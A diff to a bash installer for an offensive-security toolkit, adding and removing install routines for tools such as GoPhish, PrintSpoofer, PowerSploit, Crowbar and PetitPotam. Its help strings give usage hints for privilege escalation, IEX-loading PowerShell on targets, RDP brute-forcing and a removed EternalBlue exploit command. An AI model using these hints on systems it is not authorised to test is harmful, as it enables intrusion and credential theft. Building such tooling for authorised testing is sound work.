   is_installed_cmd aws && { skip "AWS CLI"; return 0; }
+  arch_need "AWS CLI" "pip install awscli, or: sudo apt install awscli" amd64 arm64 || return 0
   check_tool curl curl
   check_tool unzip unzip
   ensure_dir "$TOOLS_DIR/aws-cli"
   dry_or_run "Downloading AWS CLI v2 installer" bash -c \
-    "curl -fsSL 'https://awscli.amazonaws.com/awscli-exe-linux-x86_64.zip' -o '$TOOLS_DIR/aws-cli/awscliv2.zip'"
+    "rf_dl 'https://awscli.amazonaws.com/awscli-exe-linux-${ARCH_UNAME}.zip' '$TOOLS_DIR/aws-cli/awscliv2.zip'" || return 1
   dry_or_run "Extracting AWS CLI v2 installer" bash -c \
     "unzip -q -o '$TOOLS_DIR/aws-cli/awscliv2.zip' -d '$TOOLS_DIR/aws-cli'"
   dry_or_run "Running AWS CLI v2 installer" sudo "$TOOLS_DIR/aws-cli/aws/install"
@@ -1677,7 +1722,7 @@ install_pacu() {
   is_installed_file "$TOOLS_DIR/pacu/.git" && { skip "Pacu"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning Pacu" git clone --quiet https://github.com/RhinoSecurityLabs/pacu.git "$TOOLS_DIR/pacu"
+  dry_or_run "Cloning Pacu" rf_clone --quiet https://github.com/RhinoSecurityLabs/pacu.git "$TOOLS_DIR/pacu" || return 1
   dry_or_run "Running Pacu's install.sh (sets up its own venv)" bash -c "cd '$TOOLS_DIR/pacu' && sh install.sh"
   info "Requires the AWS CLI tool's credentials (or its own 'set_keys') — launch with: cd $TOOLS_DIR/pacu && sh pacu.sh"
 }
@@ -1688,6 +1733,7 @@ TOOL_DESC[gophish]="Open-source phishing campaign framework — templates, landi
 TOOL_CHECK[gophish]="file:$TOOLS_DIR/gophish/gophish"
 install_gophish() {
   is_installed_file "$TOOLS_DIR/gophish/gophish" && { skip "GoPhish"; return 0; }
+  arch_need "GoPhish" "upstream publishes x86_64 only; build from source per the gophish docs" amd64 || return 0
   ensure_dir "$TOOLS_DIR/gophish"
   if [ "$DRY_RUN" = true ]; then
     echo -e "${DIM}[dry-run]${NC} would resolve the latest GoPhish release from the GitHub API and download+extract its linux-64bit zip"
@@ -1695,12 +1741,12 @@ install_gophish() {
     check_tool curl curl
     check_tool unzip unzip
     local url
-    url="$(curl -fsSL https://api.github.com/repos/gophish/gophish/releases/latest | grep -Po '"browser_download_url":\s*"\K[^"]*linux-64bit\.zip' | head -1)"
+    url="$(rf_gh_asset gophish/gophish 'linux-64bit\.zip')"
     if [ -z "$url" ]; then
       error "Couldn't resolve the latest GoPhish linux-64bit release asset from the GitHub API — check network/rate limits and try again."
       return 1
     fi
-    run_step "Downloading GoPhish" wget -q -O "$TOOLS_DIR/gophish/gophish.zip" "$url"
+    run_step "Downloading GoPhish" rf_wget -q -O "$TOOLS_DIR/gophish/gophish.zip" "$url" || return 1
     run_step "Extracting GoPhish" unzip -q -o "$TOOLS_DIR/gophish/gophish.zip" -d "$TOOLS_DIR/gophish"
     run_step "Making gophish binary executable" chmod +x "$TOOLS_DIR/gophish/gophish"
   fi
@@ -1863,15 +1909,6 @@ install_theharvester() {
   apt_install theharvester "pipx install theHarvester  (https://github.com/laramies/theHarvester)"
 }
 
-TOOL_NAME[spiderfoot]="SpiderFoot"
-TOOL_DESC[spiderfoot]="Automated OSINT with 200+ modules and a local web UI for pivoting through results."
-TOOL_CHECK[spiderfoot]="apt:spiderfoot"
-install_spiderfoot() {
-  is_installed_apt spiderfoot && { skip "SpiderFoot"; return 0; }
-  apt_install spiderfoot "https://github.com/smicallef/spiderfoot (clone + pip install -r requirements.txt)"
-  info "Launch with: spiderfoot -l 127.0.0.1:5001 (web UI)"
-}
-
 TOOL_NAME[amass]="Amass"
 TOOL_DESC[amass]="OWASP subdomain enumeration and external attack-surface mapping."
 TOOL_CHECK[amass]="apt:amass"
@@ -1909,22 +1946,6 @@ install_ghunt() {
   info "Run 'ghunt login' once to authenticate before using its lookup commands."
 }
 
-TOOL_NAME[recon_ng]="Recon-ng"
-TOOL_DESC[recon_ng]="Modular web recon framework — Metasploit-style workspace with dozens of API-backed recon modules."
-TOOL_CHECK[recon_ng]="apt:recon-ng"
-install_recon_ng() {
-  is_installed_apt recon-ng && { skip "Recon-ng"; return 0; }
-  apt_install recon-ng "https://github.com/lanmaster53/recon-ng (clone + pip install -r REQUIREMENTS)"
-}
-
-TOOL_NAME[dnsrecon]="dnsrecon"
-TOOL_DESC[dnsrecon]="DNS enumeration — records, zone transfers, subdomain brute-forcing, SRV/reverse lookups."
-TOOL_CHECK[dnsrecon]="apt:dnsrecon"
-install_dnsrecon() {
-  is_installed_apt dnsrecon && { skip "dnsrecon"; return 0; }
-  apt_install dnsrecon "pipx install dnsrecon  (https://github.com/darkoperator/dnsrecon)"
-}
-
 TOOL_NAME[sublist3r]="Sublist3r"
 TOOL_DESC[sublist3r]="Subdomain enumeration aggregating multiple search engines and DNS sources."
 TOOL_CHECK[sublist3r]="apt:sublist3r"
@@ -1939,14 +1960,6 @@ TOOL_CHECK[metagoofil]="apt:metagoofil"
 install_metagoofil() {
   is_installed_apt metagoofil && { skip "Metagoofil"; return 0; }
   apt_install metagoofil "pipx install metagoofil  (https://github.com/opsdisk/metagoofil)"
-}
-
-TOOL_NAME[exiftool]="ExifTool"
-TOOL_DESC[exiftool]="Reads/strips metadata from images and documents — GPS coordinates, authorship, software versions, device info."
-TOOL_CHECK[exiftool]="cmd:exiftool"
-install_exiftool() {
-  is_installed_cmd exiftool && { skip "ExifTool"; return 0; }
-  apt_install libimage-exiftool-perl "https://exiftool.org/ (or 'cpan Image::ExifTool')"
 }
 
 TOOL_NAME[holehe]="Holehe"
@@ -1978,14 +1991,6 @@ install_shodan_cli() {
 }
 
 # ── Web App Pentesting ───────────────────────────────────────────
-TOOL_NAME[burpsuite]="Burp Suite Community"
-TOOL_DESC[burpsuite]="Industry-standard intercepting proxy for manual and semi-automated web app testing."
-TOOL_CHECK[burpsuite]="apt:burpsuite"
-install_burpsuite() {
-  is_installed_apt burpsuite && { skip "Burp Suite Community"; return 0; }
-  apt_install burpsuite "https://portswigger.net/burp/releases/community (run the Linux installer .sh)"
-}
-
 TOOL_NAME[ffuf]="ffuf"
 TOOL_DESC[ffuf]="Fast Go-based fuzzer — directories, parameters, headers, vhosts, not just paths."
 TOOL_CHECK[ffuf]="apt:ffuf"
@@ -2011,29 +2016,37 @@ install_nuclei() {
   dry_or_run "Updating nuclei templates" nuclei -update-templates
 }
 
+TOOL_NAME[httpx]="httpx (ProjectDiscovery)"
+TOOL_DESC[httpx]="Fast HTTP probing (ProjectDiscovery) — tech detection, status/title/screenshot, chains into nuclei/katana."
+# Kali/Parrot package the command as httpx-toolkit (the plain 'httpx' apt
+# name collides with the Python httpx HTTP library) — both the binary name
+# and the apt package differ from upstream, so check and install by hand.
+TOOL_CHECK[httpx]="apt:httpx-toolkit cmd:httpx-toolkit file:$HOME/go/bin/httpx"
+install_httpx() {
+  if is_installed_cmd httpx-toolkit || is_installed_apt httpx-toolkit || [ -x "$HOME/go/bin/httpx" ]; then
+    skip "httpx (ProjectDiscovery)"
+    return 0
+  fi
+  apt_install httpx-toolkit "go install github.com/projectdiscovery/httpx/cmd/httpx@latest  (https://github.com/projectdiscovery/httpx)"
+}
+
+TOOL_NAME[katana]="katana"
+TOOL_DESC[katana]="Fast, headless-capable web crawler (ProjectDiscovery) — feeds URLs into httpx/nuclei pipelines."
+TOOL_CHECK[katana]="apt:katana cmd:katana"
+install_katana() {
+  if is_installed_apt katana || is_installed_cmd katana; then
+    skip "katana"
+    return 0
+  fi
+  apt_install katana "go install github.com/projectdiscovery/katana/cmd/katana@latest  (https://github.com/projectdiscovery/katana)"
+}
+
 TOOL_NAME[feroxbuster]="feroxbuster"
 TOOL_DESC[feroxbuster]="Recursive content discovery, faster than dirsearch on large directory trees."
 TOOL_CHECK[feroxbuster]="apt:feroxbuster"
 install_feroxbuster() {
   is_installed_apt feroxbuster && { skip "feroxbuster"; return 0; }
   apt_install feroxbuster "https://github.com/epi052/feroxbuster (install script or 'cargo install feroxbuster')"
-}
-
-TOOL_NAME[wpscan]="WPScan"
-TOOL_DESC[wpscan]="WordPress-specific vulnerability, plugin, and user enumeration scanner."
-TOOL_CHECK[wpscan]="apt:wpscan"
-install_wpscan() {
-  is_installed_apt wpscan && { skip "WPScan"; return 0; }
-  apt_install wpscan "gem install wpscan  (https://github.com/wpscanteam/wpscan)" || return 1
-  info "Free-tier vuln data needs a WPVDB API token — set one with: wpscan --api-token <token>"
-}
-
-TOOL_NAME[nikto]="Nikto"
-TOOL_DESC[nikto]="Classic web server scanner — dangerous files, outdated software, default content, misconfigurations."
-TOOL_CHECK[nikto]="apt:nikto"
-install_nikto() {
-  is_installed_apt nikto && { skip "Nikto"; return 0; }
-  apt_install nikto "git clone https://github.com/sullo/nikto (run program/nikto.pl)"
 }
 
 TOOL_NAME[wfuzz]="wfuzz"
@@ -2044,28 +2057,12 @@ install_wfuzz() {
   apt_install wfuzz "pipx install wfuzz  (https://github.com/xmendez/wfuzz)"
 }
 
-TOOL_NAME[whatweb]="WhatWeb"
-TOOL_DESC[whatweb]="Web technology fingerprinting — CMS, frameworks, JS libraries, server software, version leaks."
-TOOL_CHECK[whatweb]="apt:whatweb"
-install_whatweb() {
-  is_installed_apt whatweb && { skip "WhatWeb"; return 0; }
-  apt_install whatweb "git clone https://github.com/urbanadventurer/WhatWeb (run ./whatweb)"
-}
-
 TOOL_NAME[testssl]="testssl.sh"
 TOOL_DESC[testssl]="TLS/SSL configuration scanner — protocol/cipher weaknesses, cert issues, known vulns (Heartbleed, etc.)."
 TOOL_CHECK[testssl]="apt:testssl.sh"
 install_testssl() {
   is_installed_apt testssl.sh && { skip "testssl.sh"; return 0; }
   apt_install testssl.sh "git clone https://github.com/drwetter/testssl.sh (run ./testssl.sh)"
-}
-
-TOOL_NAME[commix]="Commix"
-TOOL_DESC[commix]="Automated OS command injection detection and exploitation."
-TOOL_CHECK[commix]="apt:commix"
-install_commix() {
-  is_installed_apt commix && { skip "Commix"; return 0; }
-  apt_install commix "git clone https://github.com/commixproject/commix (run ./commix.py)"
 }
 
 TOOL_NAME[arjun]="Arjun"
@@ -2084,7 +2081,7 @@ install_jwt_tool() {
   is_installed_file "$TOOLS_DIR/jwt_tool/venv" && { skip "jwt_tool"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning jwt_tool" git clone --quiet https://github.com/ticarpi/jwt_tool.git "$TOOLS_DIR/jwt_tool"
+  dry_or_run "Cloning jwt_tool" rf_clone --quiet https://github.com/ticarpi/jwt_tool.git "$TOOLS_DIR/jwt_tool" || return 1
   ensure_py_venv
   dry_or_run "Creating venv for jwt_tool" python3 -m venv "$TOOLS_DIR/jwt_tool/venv"
   dry_or_run "Installing jwt_tool requirements" bash -c \
@@ -2100,7 +2097,7 @@ install_xsstrike() {
   is_installed_file "$TOOLS_DIR/XSStrike/venv" && { skip "XSStrike"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning XSStrike" git clone --quiet https://github.com/s0md3v/XSStrike.git "$TOOLS_DIR/XSStrike"
+  dry_or_run "Cloning XSStrike" rf_clone --quiet https://github.com/s0md3v/XSStrike.git "$TOOLS_DIR/XSStrike" || return 1
   ensure_py_venv
   dry_or_run "Creating venv for XSStrike" python3 -m venv "$TOOLS_DIR/XSStrike/venv"
   dry_or_run "Installing XSStrike requirements" bash -c \
@@ -2120,22 +2117,6 @@ install_xsstrike() {
 # ═════════════════════════════════════════════════════════════════
 
 # ── Password Cracking ──────────────────────────────────────────
-TOOL_NAME[hashcat]="Hashcat"
-TOOL_DESC[hashcat]="GPU-accelerated password/hash cracker (NetNTLMv2, AS-REP, Kerberoast/TGS-REP, NTLM, and hundreds more modes)."
-TOOL_CHECK[hashcat]="apt:hashcat"
-install_hashcat() {
-  is_installed_apt hashcat && { skip "Hashcat"; return 0; }
-  apt_install hashcat "https://github.com/hashcat/hashcat (download the release binaries)"
-}
-
-TOOL_NAME[john]="John the Ripper"
-TOOL_DESC[john]="CPU password cracker and hash-prep toolkit (the Jumbo build ships *2john converters for tickets, zip, ssh keys, etc.)."
-TOOL_CHECK[john]="apt:john cmd:john"
-install_john() {
-  if is_installed_apt john || is_installed_cmd john; then skip "John the Ripper"; return 0; fi
-  apt_install john "John the Ripper Jumbo: https://github.com/openwall/john (build from source)"
-}
-
 # ── OSINT (additions) ──────────────────────────────────────────
 TOOL_NAME[bbot]="bbot"
 TOOL_DESC[bbot]="Recursive OSINT / attack-surface scanner (subdomains, ports, web, cloud buckets) from BlackLantern — modular, chainable recon."
@@ -2153,7 +2134,7 @@ TOOL_CHECK[subfinder]="cmd:subfinder file:$HOME/go/bin/subfinder"
 install_subfinder() {
   if is_installed_cmd subfinder || is_installed_file "$HOME/go/bin/subfinder"; then skip "subfinder"; return 0; fi
   check_tool go golang-go
-  dry_or_run "Installing subfinder via go install" go install github.com/projectdiscovery/subfinder/v2/cmd/subfinder@latest
+  dry_or_run "Installing subfinder via go install" go install "$(rf_go_spec github.com/projectdiscovery/subfinder/v2/cmd/subfinder)"
   if ! grep -q 'HOME/go/bin' "$HOME/.zshrc" 2>/dev/null; then
     echo 'export PATH=$PATH:$HOME/go/bin' >> "$HOME/.zshrc"
     info "Added \$HOME/go/bin to PATH in ~/.zshrc — restart your shell or 'source ~/.zshrc'"
@@ -2167,58 +2148,22 @@ install_breach_parse() {
   is_installed_file "$TOOLS_DIR/breach-parse/.git" && { skip "breach-parse"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning breach-parse" git clone --quiet https://github.com/hmaverickadams/breach-parse "$TOOLS_DIR/breach-parse"
+  dry_or_run "Cloning breach-parse" rf_clone --quiet https://github.com/hmaverickadams/breach-parse "$TOOLS_DIR/breach-parse" || return 1
   info "Needs the BreachCompilation dataset locally. Run: $TOOLS_DIR/breach-parse/breach-parse.sh @<DOMAIN> out.txt /path/to/BreachCompilation/"
 }
 
 # ── Web App Pentesting (additions) ─────────────────────────────
-TOOL_NAME[wafw00f]="wafw00f"
-TOOL_DESC[wafw00f]="Fingerprints which WAF/CDN sits in front of a web app so you can plan evasion."
-TOOL_CHECK[wafw00f]="apt:wafw00f cmd:wafw00f"
-install_wafw00f() {
-  if is_installed_apt wafw00f || is_installed_cmd wafw00f; then skip "wafw00f"; return 0; fi
-  apt_install wafw00f "pipx install wafw00f  (https://github.com/EnableSecurity/wafw00f)"
-}
-
-TOOL_NAME[whatwaf]="WhatWaf"
-TOOL_DESC[whatwaf]="WAF detection plus tamper/bypass suggestions — complements wafw00f with evasion payloads."
-TOOL_CHECK[whatwaf]="pipx:whatwaf cmd:whatwaf"
-install_whatwaf() {
-  is_installed_pipx whatwaf && { skip "WhatWaf"; return 0; }
-  is_installed_cmd whatwaf && { skip "WhatWaf"; return 0; }
-  check_tool pipx pipx
-  dry_or_run "Installing WhatWaf via pipx" pipx install whatwaf
-}
-
-TOOL_NAME[webtech]="webtech"
-TOOL_DESC[webtech]="Wappalyzer-style web technology fingerprinting from the CLI (frameworks, CMS, libraries, versions)."
-TOOL_CHECK[webtech]="pipx:webtech cmd:webtech"
-install_webtech() {
-  is_installed_pipx webtech && { skip "webtech"; return 0; }
-  is_installed_cmd webtech && { skip "webtech"; return 0; }
-  check_tool pipx pipx
-  dry_or_run "Installing webtech via pipx" pipx install webtech
-}
-
 TOOL_NAME[webanalyze]="webanalyze"
 TOOL_DESC[webanalyze]="Wappalyzer fingerprinting at scale (Go) — crawl and tech-ID many hosts quickly."
 TOOL_CHECK[webanalyze]="cmd:webanalyze file:$HOME/go/bin/webanalyze"
 install_webanalyze() {
   if is_installed_cmd webanalyze || is_installed_file "$HOME/go/bin/webanalyze"; then skip "webanalyze"; return 0; fi
   check_tool go golang-go
-  dry_or_run "Installing webanalyze via go install" go install github.com/rverton/webanalyze/cmd/webanalyze@latest
+  dry_or_run "Installing webanalyze via go install" go install "$(rf_go_spec github.com/rverton/webanalyze/cmd/webanalyze)"
   if ! grep -q 'HOME/go/bin' "$HOME/.zshrc" 2>/dev/null; then
     echo 'export PATH=$PATH:$HOME/go/bin' >> "$HOME/.zshrc"
     info "Added \$HOME/go/bin to PATH in ~/.zshrc — restart your shell or 'source ~/.zshrc'"
   fi
-}
-
-TOOL_NAME[joomscan]="joomscan"
-TOOL_DESC[joomscan]="OWASP Joomla vulnerability/enumeration scanner."
-TOOL_CHECK[joomscan]="apt:joomscan cmd:joomscan"
-install_joomscan() {
-  if is_installed_apt joomscan || is_installed_cmd joomscan; then skip "joomscan"; return 0; fi
-  apt_install joomscan "git clone https://github.com/OWASP/joomscan"
 }
 
 TOOL_NAME[cmsmap]="CMSmap"
@@ -2228,7 +2173,7 @@ install_cmsmap() {
   is_installed_pipx cmsmap && { skip "CMSmap"; return 0; }
   is_installed_cmd cmsmap && { skip "CMSmap"; return 0; }
   check_tool pipx pipx
-  dry_or_run "Installing CMSmap via pipx" pipx install git+https://github.com/Dionach/CMSmap.git
+  dry_or_run "Installing CMSmap via pipx" pipx install "$(rf_git_spec https://github.com/Dionach/CMSmap.git)"
 }
 
 TOOL_NAME[sslyze]="SSLyze"
@@ -2242,6 +2187,47 @@ install_sslyze() {
 }
 
 # ── Pivoting & Tunneling (additions) ───────────────────────────
+# ── RDP clients: Remmina (GUI) and FreeRDP 3 (xfreerdp3 CLI) ──
+# Remmina's RDP plugin links the same FreeRDP 3 libraries xfreerdp3 uses.
+# Versions come from dpkg (clean upstream number); xfreerdp3 falls back to
+# its own --version output if it was installed some other way.
+_apt_ver() {   # <pkg> -> upstream version, or nothing if not installed
+  local v; v="$(dpkg-query -W -f='${db:Status-Abbrev} ${Version}\n' "$1" 2>/dev/null)"
+  [[ "$v" == ii* ]] || return 0
+  v="${v#ii}"; v="${v#"${v%%[![:space:]]*}"}"; v="${v#*:}"; v="${v%%[-+~]*}"; echo "$v"
+}
+rdp_ver_remmina() {
+  local v; v="$(_apt_ver remmina)"
+  if [ -z "$v" ] && command -v remmina >/dev/null 2>&1; then
+    v="$(timeout 5 remmina --version 2>/dev/null | grep -oE '[0-9]+\.[0-9]+(\.[0-9]+)?' | head -1)"
+  fi
+  echo "$v"
+}
+rdp_ver_xfreerdp3() {
+  local v; v="$(_apt_ver freerdp3-x11)"
+  if [ -z "$v" ] && command -v xfreerdp3 >/dev/null 2>&1; then
+    v="$(timeout 5 xfreerdp3 --version 2>/dev/null | grep -oE 'version [0-9]+\.[0-9]+(\.[0-9]+)?' | head -1 | cut -d' ' -f2)"
+  fi
+  echo "$v"
+}
+
+TOOL_NAME[remmina]="Remmina"
+TOOL_DESC[remmina]="GTK remote-desktop client with saved profiles — RDP (via FreeRDP), VNC, SSH and SPICE."
+TOOL_CHECK[remmina]="apt:remmina cmd:remmina"
+install_remmina() {
+  if is_installed_apt remmina || is_installed_cmd remmina; then skip "Remmina"; return 0; fi
+  apt_install_multi remmina remmina-plugin-rdp remmina-plugin-vnc remmina-plugin-secret
+}
+
+TOOL_NAME[xfreerdp3]="xfreerdp3 (FreeRDP 3)"
+TOOL_DESC[xfreerdp3]="FreeRDP 3 command-line RDP client — scriptable, /pth pass-the-hash (Restricted Admin), drive redirection."
+TOOL_CHECK[xfreerdp3]="apt:freerdp3-x11 cmd:xfreerdp3"
+install_xfreerdp3() {
+  if is_installed_apt freerdp3-x11 || is_installed_cmd xfreerdp3; then skip "xfreerdp3"; return 0; fi
+  if apt_available freerdp3-x11; then apt_install freerdp3-x11
+  else apt_install freerdp2-x11 "older FreeRDP 2 (provides 'xfreerdp', not 'xfreerdp3')"; fi
+}
+
 TOOL_NAME[rdp2tcp]="rdp2tcp"
 TOOL_DESC[rdp2tcp]="Tunnels TCP forwards over an existing RDP virtual channel — pivot through a host you can only reach via RDP."
 TOOL_CHECK[rdp2tcp]="file:$TOOLS_DIR/rdp2tcp/.git"
@@ -2249,27 +2235,11 @@ install_rdp2tcp() {
   is_installed_file "$TOOLS_DIR/rdp2tcp/.git" && { skip "rdp2tcp"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning rdp2tcp" git clone --quiet https://github.com/V-E-O/rdp2tcp "$TOOLS_DIR/rdp2tcp"
+  dry_or_run "Cloning rdp2tcp" rf_clone --quiet https://github.com/V-E-O/rdp2tcp "$TOOLS_DIR/rdp2tcp" || return 1
   info "Build the Linux client with 'make' in $TOOLS_DIR/rdp2tcp; transfer rdp2tcp.exe to the Windows RDP session."
 }
 
 # ── Command & Control / Shells (additions) ─────────────────────
-TOOL_NAME[metasploit]="Metasploit Framework"
-TOOL_DESC[metasploit]="The exploitation framework — exploits, payloads (msfvenom), Meterpreter, post modules, psexec/autoroute/socks pivoting."
-TOOL_CHECK[metasploit]="cmd:msfconsole apt:metasploit-framework"
-install_metasploit() {
-  if is_installed_cmd msfconsole || is_installed_apt metasploit-framework; then skip "Metasploit Framework"; return 0; fi
-  apt_install metasploit-framework "nightly installer: curl https://raw.githubusercontent.com/rapid7/metasploit-omnibus/master/config/templates/metasploit-framework-wrappers/msfupdate.erb > msfinstall && chmod +x msfinstall && sudo ./msfinstall"
-}
-
-TOOL_NAME[evil_winrm]="Evil-WinRM"
-TOOL_DESC[evil_winrm]="Interactive WinRM shell with upload/download, pass-the-hash, and certificate auth — the standard remote-shell for domain creds."
-TOOL_CHECK[evil_winrm]="apt:evil-winrm cmd:evil-winrm"
-install_evil_winrm() {
-  if is_installed_apt evil-winrm || is_installed_cmd evil-winrm; then skip "Evil-WinRM"; return 0; fi
-  apt_install evil-winrm "gem install evil-winrm  (https://github.com/Hackplayers/evil-winrm)"
-}
-
 TOOL_NAME[pypsrp]="pypsrp"
 TOOL_DESC[pypsrp]="Python PowerShell Remoting Protocol client (WinRM over NTLM/Kerberos/CredSSP) — installed into its own venv since it is a library, not a CLI."
 TOOL_CHECK[pypsrp]="file:$TOOLS_DIR/pypsrp/.venv"
@@ -2298,30 +2268,8 @@ install_crowbar() {
   is_installed_file "$TOOLS_DIR/crowbar/.git" && { skip "Crowbar"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning Crowbar" git clone --quiet https://github.com/galkan/crowbar "$TOOLS_DIR/crowbar"
+  dry_or_run "Cloning Crowbar" rf_clone --quiet https://github.com/galkan/crowbar "$TOOLS_DIR/crowbar" || return 1
   info "Run via: python3 $TOOLS_DIR/crowbar/crowbar.py -b rdp -s <IP>/32 -u <USER> -C <WORDLIST>"
-}
-
-TOOL_NAME[autoblue]="AutoBlue-MS17-010"
-TOOL_DESC[autoblue]="Scripted EternalBlue (MS17-010) SMBv1 RCE exploit with shellcode generators — classic unauth Windows RCE."
-TOOL_CHECK[autoblue]="file:$TOOLS_DIR/AutoBlue-MS17-010/.git"
-install_autoblue() {
-  is_installed_file "$TOOLS_DIR/AutoBlue-MS17-010/.git" && { skip "AutoBlue-MS17-010"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning AutoBlue-MS17-010" git clone --quiet https://github.com/3ndG4me/AutoBlue-MS17-010 "$TOOLS_DIR/AutoBlue-MS17-010"
-  info "Generate shellcode (shellcode/shell_prep.sh), then: python3 $TOOLS_DIR/AutoBlue-MS17-010/eternalblue_exploit7.py <IP> shellcode/sc_x64.bin"
-}
-
-TOOL_NAME[sticky_keys_slayer]="Sticky-Keys-Slayer"
-TOOL_DESC[sticky_keys_slayer]="Detects sethc/utilman (sticky-keys) RDP backdoors across a range of hosts."
-TOOL_CHECK[sticky_keys_slayer]="file:$TOOLS_DIR/Sticky-Keys-Slayer/.git"
-install_sticky_keys_slayer() {
-  is_installed_file "$TOOLS_DIR/Sticky-Keys-Slayer/.git" && { skip "Sticky-Keys-Slayer"; return 0; }
-  check_tool git git
-  ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning Sticky-Keys-Slayer" git clone --quiet https://github.com/linuz/Sticky-Keys-Slayer "$TOOLS_DIR/Sticky-Keys-Slayer"
-  info "Run via: $TOOLS_DIR/Sticky-Keys-Slayer/stickyKeysSlayer.sh (needs xdotool/imagemagick/tesseract)."
 }
 
 # ── Privilege Escalation (additions) ───────────────────────────
@@ -2332,7 +2280,7 @@ install_printspoofer() {
   is_installed_file "$TOOLS_DIR/windows-bins/PrintSpoofer64.exe" && { skip "PrintSpoofer"; return 0; }
   ensure_dir "$TOOLS_DIR/windows-bins"
   dry_or_run "Downloading PrintSpoofer64.exe" bash -c \
-    "wget -q -O '$TOOLS_DIR/windows-bins/PrintSpoofer64.exe' https://github.com/itm4n/PrintSpoofer/releases/latest/download/PrintSpoofer64.exe"
+    "rf_wget -q -O '$TOOLS_DIR/windows-bins/PrintSpoofer64.exe' https://github.com/itm4n/PrintSpoofer/releases/latest/download/PrintSpoofer64.exe" || return 1
   info "Windows tool — transfer to target: PrintSpoofer64.exe -i -c cmd"
 }
 
@@ -2343,7 +2291,7 @@ install_rawcopy() {
   is_installed_file "$TOOLS_DIR/RawCopy/.git" && { skip "RawCopy"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning RawCopy" git clone --quiet https://github.com/jschicht/RawCopy "$TOOLS_DIR/RawCopy"
+  dry_or_run "Cloning RawCopy" rf_clone --quiet https://github.com/jschicht/RawCopy "$TOOLS_DIR/RawCopy" || return 1
   info "Windows tool — the prebuilt RawCopy64.exe is in the repo; transfer it to the target."
 }
 
@@ -2354,7 +2302,7 @@ install_set_userrights() {
   is_installed_file "$TOOLS_DIR/windows-scripts/SCOM-Scripts-and-SQL/.git" && { skip "Set-UserRights.ps1"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR/windows-scripts"
-  dry_or_run "Cloning SCOM-Scripts-and-SQL (for Set-UserRights.ps1)" git clone --quiet --depth 1 https://github.com/blakedrumm/SCOM-Scripts-and-SQL "$TOOLS_DIR/windows-scripts/SCOM-Scripts-and-SQL"
+  dry_or_run "Cloning SCOM-Scripts-and-SQL (for Set-UserRights.ps1)" rf_clone --quiet --depth 1 https://github.com/blakedrumm/SCOM-Scripts-and-SQL "$TOOLS_DIR/windows-scripts/SCOM-Scripts-and-SQL" || return 1
   info "Find Set-UserRights.ps1 under $TOOLS_DIR/windows-scripts/SCOM-Scripts-and-SQL and transfer it to the Windows target."
 }
 
@@ -2376,7 +2324,7 @@ install_windapsearch() {
   is_installed_file "$TOOLS_DIR/windapsearch/.git" && { skip "windapsearch"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
-  dry_or_run "Cloning windapsearch" git clone --quiet https://github.com/ropnop/windapsearch "$TOOLS_DIR/windapsearch"
+  dry_or_run "Cloning windapsearch" rf_clone --quiet https://github.com/ropnop/windapsearch "$TOOLS_DIR/windapsearch" || return 1
   info "Run via: python3 $TOOLS_DIR/windapsearch/windapsearch.py -d <DOMAIN> -u <USER> -p <PASS> --da"
 }
 
@@ -2397,7 +2345,7 @@ install_trevorspray() {
   is_installed_pipx trevorspray && { skip "TREVORspray"; return 0; }
   is_installed_cmd trevorspray && { skip "TREVORspray"; return 0; }
   check_tool pipx pipx
-  dry_or_run "Installing TREVORspray via pipx" pipx install git+https://github.com/blacklanternsecurity/trevorspray
+  dry_or_run "Installing TREVORspray via pipx" pipx install "$(rf_git_spec https://github.com/blacklanternsecurity/trevorspray)"
 }
 
 TOOL_NAME[pypykatz]="pypykatz"
@@ -2447,7 +2395,7 @@ install_powersploit() {
   is_installed_file "$TOOLS_DIR/windows-scripts/PowerSploit/.git" && { skip "PowerSploit"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR/windows-scripts"
-  dry_or_run "Cloning PowerSploit" git clone --quiet https://github.com/PowerShellMafia/PowerSploit "$TOOLS_DIR/windows-scripts/PowerSploit"
+  dry_or_run "Cloning PowerSploit" rf_clone --quiet https://github.com/PowerShellMafia/PowerSploit "$TOOLS_DIR/windows-scripts/PowerSploit" || return 1
   info "PowerShell scripts — host over HTTP and IEX-load on target (Recon/PowerView.ps1, Privesc/PowerUp.ps1, Exfiltration/Get-GPPPassword.ps1)."
 }
 
@@ -2458,7 +2406,7 @@ install_nishang() {
   is_installed_file "$TOOLS_DIR/windows-scripts/nishang/.git" && { skip "Nishang"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR/windows-scripts"
-  dry_or_run "Cloning Nishang" git clone --quiet https://github.com/samratashok/nishang "$TOOLS_DIR/windows-scripts/nishang"
+  dry_or_run "Cloning Nishang" rf_clone --quiet https://github.com/samratashok/nishang "$TOOLS_DIR/windows-scripts/nishang" || return 1
   info "PowerShell scripts — transfer/IEX-load on the Windows target."
 }
 
@@ -2469,7 +2417,7 @@ install_powermad() {
   is_installed_file "$TOOLS_DIR/windows-scripts/Powermad.ps1" && { skip "Powermad"; return 0; }
   ensure_dir "$TOOLS_DIR/windows-scripts"
   dry_or_run "Downloading Powermad.ps1" bash -c \
-    "wget -q -O '$TOOLS_DIR/windows-scripts/Powermad.ps1' https://raw.githubusercontent.com/Kevin-Robertson/Powermad/master/Powermad.ps1"
+    "rf_wget -q -O '$TOOLS_DIR/windows-scripts/Powermad.ps1' https://raw.githubusercontent.com/Kevin-Robertson/Powermad/master/Powermad.ps1" || return 1
 }
 
 TOOL_NAME[pyldapsearch]="pyldapsearch"
@@ -2489,7 +2437,7 @@ install_petitpotam() {
   is_installed_file "$TOOLS_DIR/PetitPotam/.git" && { skip "PetitPotam"; return 0; }
   check_tool git git
   ensure_dir "$TOOLS_DIR"
